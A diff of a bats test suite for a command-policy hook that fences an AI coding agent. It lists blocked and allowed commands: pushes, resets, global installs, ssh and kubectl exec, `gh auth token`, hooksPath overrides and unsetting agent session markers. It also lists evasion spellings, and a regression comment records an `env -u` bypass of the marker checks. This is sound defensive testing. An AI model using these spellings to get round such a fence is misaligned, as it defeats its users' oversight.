@@ -18,59 +18,14 @@ fire() {
 
 # -- destructive git ----------------------------------------------------
 
-@test "blocks git push" {
-    run fire "git push origin main"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git push --force" {
-    run fire "git push --force"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git reset --hard" {
-    run fire "git reset --hard HEAD"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks bare git reset" {
-    run fire "git reset"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git rebase" {
-    run fire "git rebase main"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git cherry-pick without -x" {
-    run fire "git cherry-pick abc1234"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git reset --soft" {
-    run fire "git reset --soft HEAD~1"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git merge" {
-    run fire "git merge feature"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git filter-branch" {
-    run fire "git filter-branch --tree-filter rm a"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh pr merge" {
-    run fire "gh pr merge 123"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git checkout ." {
-    run fire "git checkout ."
-    [ "$status" -eq 2 ]
+@test "blocks destructive git and gh writes" {
+    for cmd in "git push origin main" "git push --force" "git reset --hard HEAD" "git reset" \
+        "git rebase main" "git cherry-pick abc1234" "git reset --soft HEAD~1" "git merge feature" \
+        "git filter-branch --tree-filter rm a" "gh pr merge 123" "git checkout ." \
+        "git am fix.patch" "git --exec-path=/usr/bin push"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # -- explicit-path discard (checkout -- / restore) ----------------------
@@ -103,7 +58,7 @@ fire() {
 @test "a refused path checkout says what failed, not branch rules" {
     run fire "git checkout -f -- a.txt"
     [ "$status" -eq 2 ]
-    [[ "$output" == *"checkout [-q] -- <explicit-file-paths>"* ]]
+    [[ "$output" == *"checkout [-q] -- <explicit-file-paths>"* ]] || false
     [[ "$output" != *"stay on the current branch"* ]]
 }
 
@@ -222,13 +177,8 @@ fire() {
     done
 }
 
-@test "blocks git clean -fd" {
-    run fire "git clean -fd"
-    [ "$status" -eq 2 ]
-}
-
 @test "blocks git clean -f whatever the flag order, keeps dry-run" {
-    for cmd in "git clean -d -f" "git clean -x -f" "git clean -f -d" "git clean -d -i"; do
+    for cmd in "git clean -fd" "git clean -d -f" "git clean -x -f" "git clean -f -d" "git clean -d -i"; do
         run fire "$cmd"
         [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
     done
@@ -261,24 +211,11 @@ fire() {
     [ "$status" -eq 0 ]
 }
 
-@test "allows git status" {
-    run fire "git status"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows git log" {
-    run fire "git log --oneline -10"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows git diff" {
-    run fire "git diff --cached"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows git apply" {
-    run fire "git apply fix.patch"
-    [ "$status" -eq 0 ]
+@test "allows read-only git status, log, diff and apply" {
+    for cmd in "git status" "git log --oneline -10" "git diff --cached" "git apply fix.patch"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 @test "allows git apply in a scratch clone" {
@@ -291,41 +228,22 @@ fire() {
     [ "$status" -eq 0 ]
 }
 
-@test "blocks git am" {
-    run fire "git am fix.patch"
-    [ "$status" -eq 2 ]
-}
-
 # -- git config: reads through, writes fenced -----------------------------
 
-@test "allows git config --get" {
-    run fire "git config --get user.name"
-    [ "$status" -eq 0 ]
+@test "allows git config reads, alone or chained" {
+    for cmd in "git config --get user.name" "git config --get core.hooksPath; echo done" \
+        "git config user.email && echo ok"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
-@test "allows git config --get chained with another command" {
-    run fire "git config --get core.hooksPath; echo done"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a bare git config read chained with &&" {
-    run fire "git config user.email && echo ok"
-    [ "$status" -eq 0 ]
-}
-
-@test "blocks git config key value" {
-    run fire "git config user.name mallory"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git config key value chained after a read" {
-    run fire "git config --get user.name; git config user.name mallory"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git config --global" {
-    run fire "git config --global user.email x@example.com"
-    [ "$status" -eq 2 ]
+@test "blocks git config writes, alone, chained after a read or global" {
+    for cmd in "git config user.name mallory" "git config --get user.name; git config user.name mallory" \
+        "git config --global user.email x@example.com"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # -- tag / branch / config: known reads through, everything else fenced ----
@@ -381,24 +299,12 @@ fire() {
 # checked pre-strip -- the global-option normalisation would otherwise erase
 # the override before any pattern sees it.
 
-@test "blocks -c core.hooksPath" {
-    run fire "git -c core.hooksPath=/dev/null commit -m x"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a glued -ccore.hooksPath" {
-    run fire "git -ccore.hooksPath=/dev/null commit -m x"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks -c commit.gpgsign=false" {
-    run fire "git -c commit.gpgsign=false commit -m x"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a --config-env hook override" {
-    run fire "git --config-env=core.hooksPath=EVIL commit -m x"
-    [ "$status" -eq 2 ]
+@test "blocks -c and --config-env overrides, glued or not" {
+    for cmd in "git -c core.hooksPath=/dev/null commit -m x" "git -ccore.hooksPath=/dev/null commit -m x" \
+        "git -c commit.gpgsign=false commit -m x" "git --config-env=core.hooksPath=EVIL commit -m x"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "allows a benign -c" {
@@ -408,19 +314,11 @@ fire() {
 
 # glued global options must not dodge the subcommand anchors
 
-@test "blocks git push behind a glued -c" {
-    run fire "git -cfoo=bar push"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git push behind a glued -C" {
-    run fire "git -C/tmp/repo push"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git push behind --config-env" {
-    run fire "git --config-env=user.name=U push"
-    [ "$status" -eq 2 ]
+@test "blocks git push behind a glued global option" {
+    for cmd in "git -cfoo=bar push" "git -C/tmp/repo push" "git --config-env=user.name=U push"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # -- gh api: reads through, writes fenced --------------------------------
@@ -430,24 +328,20 @@ fire() {
 # form of it. review-thread `isResolved` has no REST equivalent, so fencing
 # graphql out costs a capability with no workaround.
 
-@test "allows a rest read" {
-    run fire "gh api repos/o/r/pulls/1/comments"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows gh pr view" {
-    run fire "gh pr view 1 --json reviews"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows field flags behind an explicit GET" {
-    run fire "gh api -X GET search/issues -f q=foo"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a graphql read" {
-    run fire "gh api graphql -f query='{ viewer { login } }'"
-    [ "$status" -eq 0 ]
+@test "allows rest reads, explicit GET with fields, and graphql reads" {
+    for cmd in "gh api repos/o/r/pulls/1/comments" "gh pr view 1 --json reviews" \
+        "gh api -X GET search/issues -f q=foo" \
+        "gh api graphql -f query='{ viewer { login } }'" \
+        "gh api graphql -f query='{ viewer { login } }' | jq -r .data.viewer.login" \
+        "gh api /graphql -f query='{ viewer { login } }'" \
+        "gh api https://api.github.com/graphql -f query='{ viewer { login } }'" \
+        "gh api graphql -f query='{ __schema { mutationType { name } } }'" \
+        "gh api graphql -f query='{ repository(owner: \"o\", name: \"r\") { mutationCount } }'" \
+        "gh api graphql -f query='{ repository(owner: \"o\", name: \"mutation-testing\") { id } }'" \
+        "gh api graphql -f query='{ viewer { login } }' | jq '.data | select(.mutationCount == null)'"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 @test "allows a graphql read with typed variables" {
@@ -457,16 +351,6 @@ fire() {
 
 @test "allows a paginated graphql read" {
     run fire "gh api graphql --paginate --slurp -f query='query(\$endCursor: String) { viewer { repositories(first: 100, after: \$endCursor) { nodes { name } pageInfo { hasNextPage endCursor } } } }'"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a graphql read piped into jq" {
-    run fire "gh api graphql -f query='{ viewer { login } }' | jq -r .data.viewer.login"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a graphql read with a leading slash" {
-    run fire "gh api /graphql -f query='{ viewer { login } }'"
     [ "$status" -eq 0 ]
 }
 
@@ -488,39 +372,11 @@ fire() {
     [ "$status" -eq 2 ]
 }
 
-@test "blocks a graphql query read from a file" {
-    run fire "gh api graphql -F query=@thread.graphql"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a graphql body read from stdin" {
-    run fire "gh api graphql --input -"
-    [ "$status" -eq 2 ]
-}
-
-@test "allows a graphql read via a full url endpoint" {
-    run fire "gh api https://api.github.com/graphql -f query='{ viewer { login } }'"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a read whose field name starts with mutation" {
-    run fire "gh api graphql -f query='{ repository(owner: \"o\", name: \"r\") { mutationCount } }'"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows schema introspection" {
-    run fire "gh api graphql -f query='{ __schema { mutationType { name } } }'"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a read against a repo called mutation-testing" {
-    run fire "gh api graphql -f query='{ repository(owner: \"o\", name: \"mutation-testing\") { id } }'"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows a graphql read piped into jq naming a mutation field" {
-    run fire "gh api graphql -f query='{ viewer { login } }' | jq '.data | select(.mutationCount == null)'"
-    [ "$status" -eq 0 ]
+@test "blocks a graphql query or body read from a file or stdin" {
+    for cmd in "gh api graphql -F query=@thread.graphql" "gh api graphql --input -"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "blocks a mutation with no space before the brace" {
@@ -533,14 +389,13 @@ fire() {
     [ "$status" -eq 2 ]
 }
 
-@test "blocks a rest write chained after a graphql read" {
-    run fire "gh api graphql -f query='{ viewer { login } }' ; gh api repos/o/r/issues -f title=x"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a rest write &&-chained after a graphql read" {
-    run fire "gh api graphql -f query='{ viewer { login } }' && gh api repos/o/r/issues -f title=x"
-    [ "$status" -eq 2 ]
+@test "blocks a rest write chained after a read" {
+    for cmd in "gh api graphql -f query='{ viewer { login } }' ; gh api repos/o/r/issues -f title=x" \
+        "gh api graphql -f query='{ viewer { login } }' && gh api repos/o/r/issues -f title=x" \
+        "gh api -X GET search/issues -f q=foo ; gh api repos/o/r/issues -f title=x"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "blocks a rest write on the line after a graphql read" {
@@ -554,56 +409,33 @@ gh api repos/o/r/issues -f title=x"
     [ "$status" -eq 2 ]
 }
 
-@test "blocks a rest write chained after a GET read" {
-    run fire "gh api -X GET search/issues -f q=foo ; gh api repos/o/r/issues -f title=x"
-    [ "$status" -eq 2 ]
-}
-
 @test "blocks a rest write whose path merely contains graphql" {
     run fire "gh api repos/o/graphql-parser/issues -f title=x"
     [ "$status" -eq 2 ]
 }
 
-@test "blocks a glued short field flag" {
-    run fire "gh api repos/o/r/issues -fbody=hi"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a glued long field flag" {
-    run fire "gh api repos/o/r/issues --field=body=hi"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a glued --input" {
-    run fire "gh api repos/o/r/rulesets --input=body.json"
-    [ "$status" -eq 2 ]
+@test "blocks glued field and input flags" {
+    for cmd in "gh api repos/o/r/issues -fbody=hi" "gh api repos/o/r/issues --field=body=hi" \
+        "gh api repos/o/r/rulesets --input=body.json"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # -- gh subcommands: reads through, writes fenced ------------------------
 
-@test "allows gh issue develop --list" {
-    run fire "gh issue develop --list 123"
-    [ "$status" -eq 0 ]
+@test "allows gh issue develop --list and -l" {
+    for cmd in "gh issue develop --list 123" "gh issue develop 123 -l"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
-@test "allows gh issue develop -l" {
-    run fire "gh issue develop 123 -l"
-    [ "$status" -eq 0 ]
-}
-
-@test "blocks gh issue develop" {
-    run fire "gh issue develop 123"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh issue develop with a branch name ending in -l" {
-    run fire "gh issue develop 123 --name feature-l"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh issue develop chained after an unrelated -l" {
-    run fire "ls -l ; gh issue develop 123"
-    [ "$status" -eq 2 ]
+@test "blocks gh issue develop, even with -l in a branch name or an earlier command" {
+    for cmd in "gh issue develop 123" "gh issue develop 123 --name feature-l" "ls -l ; gh issue develop 123"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "allows gh gist clone" {
@@ -621,73 +453,31 @@ gh api repos/o/r/issues -f title=x"
     [ "$status" -eq 0 ]
 }
 
-@test "blocks gh repo deploy-key add" {
-    run fire "gh repo deploy-key add key.pub"
-    [ "$status" -eq 2 ]
+@test "blocks gh repo deploy-key writes and checkout or revert aliases" {
+    for cmd in "gh repo deploy-key add key.pub" "gh repo deploy-key delete 1" \
+        "gh pr co 32" "gh co 32" "gh pr revert 123"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
-@test "blocks gh repo deploy-key delete" {
-    run fire "gh repo deploy-key delete 1"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh pr co (checkout alias)" {
-    run fire "gh pr co 32"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh co (top-level checkout alias)" {
-    run fire "gh co 32"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh pr revert" {
-    run fire "gh pr revert 123"
-    [ "$status" -eq 2 ]
-}
-
-@test "allows gh pr checks" {
-    run fire "gh pr checks 123"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows gh pr diff" {
-    run fire "gh pr diff 123"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows gh completion (not the co alias)" {
-    run fire "gh completion -s fish"
-    [ "$status" -eq 0 ]
+@test "allows gh reads: pr checks and diff, completion, issue and secret lists" {
+    for cmd in "gh pr checks 123" "gh pr diff 123" "gh completion -s fish" \
+        "gh issue list --state open" "gh secret list"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 # gated on purpose despite being reads: a token in agent context is an
 # exfil surface, and the other two move the worktree off what is checked
 # out. gist clone is not one of them -- it only ever writes a new dir.
 
-@test "blocks gh auth token" {
-    run fire "gh auth token"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh repo sync" {
-    run fire "gh repo sync"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh pr checkout" {
-    run fire "gh pr checkout 32"
-    [ "$status" -eq 2 ]
-}
-
-@test "allows gh issue list" {
-    run fire "gh issue list --state open"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows gh secret list" {
-    run fire "gh secret list"
-    [ "$status" -eq 0 ]
+@test "blocks gh auth token, repo sync and pr checkout" {
+    for cmd in "gh auth token" "gh repo sync" "gh pr checkout 32"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # -- gpg bypass ---------------------------------------------------------
@@ -699,166 +489,57 @@ gh api repos/o/r/issues -f title=x"
 
 # -- installs -----------------------------------------------------------
 
-@test "blocks brew install" {
-    run fire "brew install jq"
-    [ "$status" -eq 2 ]
+@test "blocks global and system installs, chained or not" {
+    for cmd in "brew install jq" "pip install requests" "pipx install black" "uv pip install foo" \
+        "uv tool install ruff" "npm install -g typescript" "npm i -g typescript" \
+        "npm install --global foo" "cargo install ripgrep" "go install github.com/x/y@latest" \
+        "sudo apt install ripgrep" "sudo apt-get install ripgrep" "cd /tmp && pip install foo"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
-@test "blocks pip install" {
-    run fire "pip install requests"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks pipx install" {
-    run fire "pipx install black"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks uv pip install" {
-    run fire "uv pip install foo"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks uv tool install" {
-    run fire "uv tool install ruff"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks npm install -g" {
-    run fire "npm install -g typescript"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks npm i -g" {
-    run fire "npm i -g typescript"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks cargo install" {
-    run fire "cargo install ripgrep"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks go install" {
-    run fire "go install github.com/x/y@latest"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks apt install" {
-    run fire "sudo apt install ripgrep"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks apt-get install" {
-    run fire "sudo apt-get install ripgrep"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks pip install when chained after another command" {
-    run fire "cd /tmp && pip install foo"
-    [ "$status" -eq 2 ]
-}
-
-@test "allows project-local npm ci" {
-    run fire "npm ci"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows project-local uv sync" {
-    run fire "uv sync"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows cargo build" {
-    run fire "cargo build --release"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows npm install (project-local, no -g)" {
-    run fire "npm install"
-    [ "$status" -eq 0 ]
+@test "allows project-local installs and builds" {
+    for cmd in "npm ci" "uv sync" "cargo build --release" "npm install"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 # -- remote ops ---------------------------------------------------------
 
-@test "blocks ssh" {
-    run fire "ssh host whoami"
-    [ "$status" -eq 2 ]
+@test "blocks ssh-family and kubectl exec remote ops" {
+    for cmd in "ssh host whoami" "scp file host:/tmp/" "kubectl exec pod -- ls" \
+        "gcloud compute ssh my-vm" "autossh -M 0 host"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
-@test "blocks scp" {
-    run fire "scp file host:/tmp/"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks kubectl exec" {
-    run fire "kubectl exec pod -- ls"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gcloud compute ssh" {
-    run fire "gcloud compute ssh my-vm"
-    [ "$status" -eq 2 ]
-}
-
-@test "allows kubectl get" {
-    run fire "kubectl get pods"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows ssh-keygen (not the ssh command itself)" {
-    run fire "ssh-keygen -y -f key"
-    [ "$status" -eq 0 ]
+@test "allows kubectl get and ssh-keygen (not the ssh command itself)" {
+    for cmd in "kubectl get pods" "ssh-keygen -y -f key"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 # -- whitespace must not open a hole ------------------------------------
 # a stray double space or a wrapped line is a formatting slip, not an
 # evasion -- neither may drop the fence.
 
-@test "blocks git push with a double space" {
-    run fire "git  push"
-    [ "$status" -eq 2 ]
+@test "blocks double-spaced and tabbed commands" {
+    for cmd in "git  push" "git$(printf '\t')push" "gh  pr  create --title x" "brew  install foo"; do
+        run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
-@test "blocks git push with a tab" {
-    run fire "git$(printf '\t')push"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks gh pr create with double spaces" {
-    run fire "gh  pr  create --title x"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks brew install with a double space" {
-    run fire "brew  install foo"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks a line-continued git push" {
+@test "blocks a line-continued or second-line git push" {
     run fire "git \\
 push"
     [ "$status" -eq 2 ]
-}
-
-@test "blocks git push on the second line of a script" {
     run fire "cd /tmp/ai
 git push"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks npm install --global (long flag)" {
-    run fire "npm install --global foo"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks git push behind --exec-path" {
-    run fire "git --exec-path=/usr/bin push"
-    [ "$status" -eq 2 ]
-}
-
-@test "blocks autossh" {
-    run fire "autossh -M 0 host"
     [ "$status" -eq 2 ]
 }
 
@@ -866,6 +547,7 @@ git push"
 # the git hooks read these to pick the strict path; no spelling of an
 # unset or an emptied environment may reach a child.
 
+# REGRESSION: env -i / -u options hid marker removal from the marker checks
 @test "blocks every spelling of unsetting a session marker" {
     for cmd in "env -uCLAUDECODE git commit -F /tmp/ai/m" "env -uAGENT_SESSION git commit -F /tmp/ai/m" \
         "env -u OPENCODE_PID git commit -F /tmp/ai/m" "env --unset=CLAUDECODE git push" \
@@ -898,58 +580,22 @@ git push"
 
 # -- benign commands ----------------------------------------------------
 
-@test "allows ls" {
-    run fire "ls -la"
-    [ "$status" -eq 0 ]
-}
-
-@test "allows echo" {
-    run fire "echo hello"
-    [ "$status" -eq 0 ]
+@test "allows ls and echo" {
+    for cmd in "ls -la" "echo hello"; do
+        run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 # -- the branch capability ----------------------------------------------
 # AGENT_UNFENCE=branch lifts the branch / worktree category only. read from
 # the policy's own environment, so the user grants it at launch.
 
-@test "branch allows git branch <name>" {
-    AGENT_UNFENCE=branch run fire "git branch feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "branch allows git switch" {
-    AGENT_UNFENCE=branch run fire "git switch main"
-    [ "$status" -eq 0 ]
-}
-
-@test "branch allows git checkout -b" {
-    AGENT_UNFENCE=branch run fire "git checkout -b feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "branch allows git checkout of an existing branch" {
-    AGENT_UNFENCE=branch run fire "git checkout main"
-    [ "$status" -eq 0 ]
-}
-
-@test "branch allows git worktree add" {
-    AGENT_UNFENCE=branch run fire "git worktree add ../wt feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "branch does not lift the destructive category" {
-    AGENT_UNFENCE=branch run fire "git branch -D feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "branch does not lift push" {
-    AGENT_UNFENCE=branch run fire "git push origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "branch does not lift rebase" {
-    AGENT_UNFENCE=branch run fire "git rebase main"
-    [ "$status" -eq 2 ]
+@test "branch does not lift push or rebase" {
+    for cmd in "git push origin feature/x" "git rebase main"; do
+        AGENT_UNFENCE=branch run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "an unrelated capability does not lift the branch fence" {
@@ -976,7 +622,7 @@ git push"
 # branch, forced or sweeping checkouts, and worktree removal stay user-run.
 
 @test "branch does not lift delete, force or move" {
-    for cmd in "git branch --delete --force feature" "git branch -d feature" "git branch -fD feature" \
+    for cmd in "git branch -D feature/x" "git branch --delete --force feature" "git branch -d feature" "git branch -fD feature" \
         "git branch -f main HEAD~3" "git branch --force main HEAD~3" "git branch -m new-name" \
         "git branch -M a b" "git branch --move a b" "git branch -C a b"; do
         AGENT_UNFENCE=branch run fire "$cmd"
@@ -1006,13 +652,13 @@ git push"
 
 @test "branch blocks name the offending token" {
     AGENT_UNFENCE=branch run fire "git switch -f main"
-    [[ "$output" == *'`git switch -f`'* ]]
+    [[ "$output" == *'`git switch -f`'* ]] || false
     AGENT_UNFENCE=branch run fire "git checkout -q ."
-    [[ "$output" == *'`git checkout .`'* ]]
+    [[ "$output" == *'`git checkout .`'* ]] || false
     AGENT_UNFENCE=branch run fire "git branch -m new-name"
-    [[ "$output" == *'`git branch -m`'* ]]
+    [[ "$output" == *'`git branch -m`'* ]] || false
     AGENT_UNFENCE=branch run fire "git branch --delete=x"
-    [[ "$output" == *'`git branch --delete`'* ]]
+    [[ "$output" == *'`git branch --delete`'* ]] || false
     AGENT_UNFENCE=branch run fire "git worktree remove ../wt"
     [[ "$output" == *'`git worktree remove`'* ]]
 }
@@ -1026,11 +672,11 @@ git push"
 }
 
 @test "branch still lifts the create and switch forms" {
-    for cmd in "git branch feature/x origin/main" "git branch -c main copy" "git branch -u origin/x" \
-        "git switch -c feature/x" "git switch --create feature/x" "git switch -" "git checkout -" \
-        "git switch --detach v1" "git checkout -q -b feature/x origin/main" \
-        "git checkout feature/x" "git checkout -q -- a.txt" "git checkout -t origin/x" \
-        "git worktree add -b x ../wt main"; do
+    for cmd in "git branch feature/x" "git branch feature/x origin/main" "git branch -c main copy" "git branch -u origin/x" \
+        "git switch main" "git switch -c feature/x" "git switch --create feature/x" "git switch -" "git checkout -" \
+        "git switch --detach v1" "git checkout -b feature/x" "git checkout -q -b feature/x origin/main" \
+        "git checkout feature/x" "git checkout main" "git checkout -q -- a.txt" "git checkout -t origin/x" \
+        "git worktree add -b x ../wt main" "git worktree add ../wt feature/x"; do
         AGENT_UNFENCE=branch run fire "$cmd"
         [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
     done
@@ -1041,49 +687,18 @@ git push"
 # that are not open by default, and nothing else.
 # reset --hard, bare reset, and everything else stay blocked regardless.
 
-@test "history allows git rebase" {
-    AGENT_UNFENCE=history run fire "git rebase main"
-    [ "$status" -eq 0 ]
+@test "history allows rebase, cherry-pick and reset --soft, bare or with a ref" {
+    for cmd in "git rebase main" "git cherry-pick abc1234" "git reset --soft HEAD~1" "git reset --soft"; do
+        AGENT_UNFENCE=history run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
-@test "history allows git cherry-pick" {
-    AGENT_UNFENCE=history run fire "git cherry-pick abc1234"
-    [ "$status" -eq 0 ]
-}
-
-@test "history allows git reset --soft" {
-    AGENT_UNFENCE=history run fire "git reset --soft HEAD~1"
-    [ "$status" -eq 0 ]
-}
-
-@test "history allows bare git reset --soft (no ref)" {
-    AGENT_UNFENCE=history run fire "git reset --soft"
-    [ "$status" -eq 0 ]
-}
-
-@test "history does not lift git reset --hard" {
-    AGENT_UNFENCE=history run fire "git reset --hard HEAD"
-    [ "$status" -eq 2 ]
-}
-
-@test "history does not lift git reset --mixed" {
-    AGENT_UNFENCE=history run fire "git reset --mixed HEAD~1"
-    [ "$status" -eq 2 ]
-}
-
-@test "history does not lift bare git reset" {
-    AGENT_UNFENCE=history run fire "git reset"
-    [ "$status" -eq 2 ]
-}
-
-@test "history does not lift push --force" {
-    AGENT_UNFENCE=history run fire "git push --force"
-    [ "$status" -eq 2 ]
-}
-
-@test "history does not lift the branch category" {
-    AGENT_UNFENCE=history run fire "git switch main"
-    [ "$status" -eq 2 ]
+@test "history does not lift reset --hard, --mixed, bare reset, push --force or branch moves" {
+    for cmd in "git reset --hard HEAD" "git reset --mixed HEAD~1" "git reset" "git push --force" "git switch main"; do
+        AGENT_UNFENCE=history run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "an unrelated capability does not lift the history fence" {
@@ -1121,54 +736,19 @@ git push"
 # autossh, kubectl exec, gcloud compute ssh. git push is its own category
 # and stays blocked regardless.
 
-@test "remote allows ssh" {
-    AGENT_UNFENCE=remote run fire "ssh host whoami"
-    [ "$status" -eq 0 ]
+@test "remote allows the ssh family and kubectl exec" {
+    for cmd in "ssh host whoami" "ssh lczyk@cantril.local uptime" "scp file host:/tmp/" \
+        "autossh -M 0 host" "kubectl exec pod -- ls" "gcloud compute ssh my-vm"; do
+        AGENT_UNFENCE=remote run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
-@test "remote allows ssh with a user@host target" {
-    AGENT_UNFENCE=remote run fire "ssh lczyk@cantril.local uptime"
-    [ "$status" -eq 0 ]
-}
-
-@test "remote allows scp" {
-    AGENT_UNFENCE=remote run fire "scp file host:/tmp/"
-    [ "$status" -eq 0 ]
-}
-
-@test "remote allows autossh" {
-    AGENT_UNFENCE=remote run fire "autossh -M 0 host"
-    [ "$status" -eq 0 ]
-}
-
-@test "remote allows kubectl exec" {
-    AGENT_UNFENCE=remote run fire "kubectl exec pod -- ls"
-    [ "$status" -eq 0 ]
-}
-
-@test "remote allows gcloud compute ssh" {
-    AGENT_UNFENCE=remote run fire "gcloud compute ssh my-vm"
-    [ "$status" -eq 0 ]
-}
-
-@test "remote does not lift push" {
-    AGENT_UNFENCE=remote run fire "git push origin main"
-    [ "$status" -eq 2 ]
-}
-
-@test "remote does not lift the branch category" {
-    AGENT_UNFENCE=remote run fire "git switch main"
-    [ "$status" -eq 2 ]
-}
-
-@test "remote does not lift the history category" {
-    AGENT_UNFENCE=remote run fire "git rebase main"
-    [ "$status" -eq 2 ]
-}
-
-@test "remote does not lift installs" {
-    AGENT_UNFENCE=remote run fire "brew install jq"
-    [ "$status" -eq 2 ]
+@test "remote does not lift push, branch, history or installs" {
+    for cmd in "git push origin main" "git switch main" "git rebase main" "brew install jq"; do
